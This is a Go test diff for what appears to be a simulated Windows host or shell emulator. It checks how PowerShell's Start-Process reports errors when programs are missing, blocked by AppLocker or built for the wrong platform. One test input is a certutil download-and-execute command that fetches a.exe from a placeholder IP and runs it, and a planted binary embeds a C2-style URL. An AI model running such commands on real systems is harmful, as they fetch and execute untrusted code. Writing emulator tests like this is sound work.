@@ -510,6 +510,46 @@ func TestModelStartProcessArgs(t *testing.T) {
 	}
 }
 
+// Start-Process fails only when the program itself cannot start. What the program prints, its
+// errors too, is its own output: dropped in its window, on the console with -NoNewWindow. Its exit
+// code is not the cmdlet's.
+func TestStartProcessChildErrors(t *testing.T) {
+	h := testHost(t)
+	h.AppLocker = true
+	put(t, h, `C:\Users\Public\b.exe`, mkPE(0x8664, "\x00https://203.0.113.9:8443/api\x00"))
+	put(t, h, `C:\Windows\Tasks\arm.exe`, mkPE(0xaa64, ""))
+	ps := func(st string) Out { return Run(h.Clone(), `powershell -c "`+st+`"`, tools) }
+	for _, st := range []string{
+		`Start-Process cmd.exe -ArgumentList '/c nosuch.exe'`,
+		`Start-Process cmd.exe -ArgumentList '/c certutil -urlcache -f http://203.0.113.7/a.exe C:\Windows\Temp\a.exe & C:\Windows\Temp\a.exe'`,
+		`Start-Process cmd -ArgumentList '/c echo a|b'`,
+		`Start-Process cmd -ArgumentList '/c C:\Users\Public\b.exe'`, // blocked inside the child
+	} {
+		if o := ps(st); o.Stderr != "" || o.Stdout != "" || o.Exit != 0 {
+			t.Errorf("%s: %+v", st, o)
+		}
+	}
+	o := ps(`Start-Process cmd.exe -ArgumentList '/c whoami & nosuch' -NoNewWindow -Wait`)
+	if !strings.Contains(o.Stdout, `iis apppool\bwpay`) || !strings.Contains(o.Stderr, "'nosuch' is not recognized") || strings.Contains(o.Stderr, "Start-Process :") || o.Exit != 0 {
+		t.Errorf("no new window: %+v", o)
+	}
+	if o := ps(`Start-Process cmd -ArgumentList '/c whoami | findstr x' -NoNewWindow -Wait`); o.Exit != 0 || o.Stderr != "" {
+		t.Errorf("child exit code: %+v", o)
+	}
+	// The program itself: not found, blocked, or not for this machine.
+	for st, want := range map[string]string{
+		`Start-Process nosuch.exe`:               "The system cannot find the file specified.",
+		`Start-Process dir`:                      "The system cannot find the file specified.", // a cmd built-in is no file
+		`Start-Process C:\Users\Public\b.exe`:    "This program is blocked by group policy.",
+		`Start-Process C:\Windows\Tasks\arm.exe`: "The specified executable is not a valid application for this OS platform.",
+		`Start-Process C:\Users\Public\none.exe`: "The system cannot find the file specified.",
+	} {
+		if o := ps(st); !strings.Contains(o.Stderr, "Start-Process : This command cannot be run due to the error: "+want) || o.Exit != 1 {
+			t.Errorf("%s: %+v", st, o)
+		}
+	}
+}
+
 // A Write-Output argument the emulator cannot evaluate sends the script to the model as one
 // PowerShell unit, and its cached answer is what the script prints.
 func TestModelWriteOutputUnit(t *testing.T) {
